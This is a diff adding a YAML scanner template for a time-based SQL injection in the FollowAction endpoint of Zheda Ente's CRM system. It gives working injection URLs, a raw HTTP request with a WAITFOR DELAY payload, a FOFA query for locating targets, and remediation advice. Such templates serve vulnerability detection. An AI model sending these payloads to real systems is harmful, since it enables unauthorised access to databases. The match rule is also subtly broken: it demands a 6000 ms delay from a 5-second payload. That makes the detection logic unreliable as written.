@@ -1,0 +1,71 @@
+Id:
+VulnIde: 'vuln-Tss-0886-2'
+Name: 'Z1-2浙大恩特-客户资源管理系统-SQL'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/entsoft/FollowAction.entphone;.js?method=updreadFlg&trk_id=a&readFlag=a%27;1--'
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/entsoft/FollowAction.entphone;.js?method=updreadFlg&trk_id=a&readFlag=a%27;WAITFOR%20DELAY%20%270:0:5%27--'
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Z1-2浙大恩特-客户资源管理系统-SQL
+
+  漏洞描述：
+
+  浙大恩特
+  客户资源管理
+  系统 FollowAction 接口处存在
+  SQL注入漏洞
+  ，未经身份认证的攻击者可以利用该漏洞获取系统数据库敏感信息，深入利用可获取服务器权限。
+
+  # 网站图片:
+
+  网络测绘:
+
+  # fofa语法：
+
+  FOFA：app="浙大恩特客户资源管理系统"
+
+  漏洞复现:
+
+  payload：
+
+  GET /entsoft/FollowAction.entphone;.js?method=updreadFlg&trk_id=a&readFlag=a%27;WAITFOR%20DELAY%20%270:0:5%27-- HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Accept-Encoding: gzip
+  Connection: close
+
+  效果图:
+  延时5秒
+  【判定依据（耗时基线）】第二步带延时 payload（`WAITFOR DELAY '0:0:5'`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-17909）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
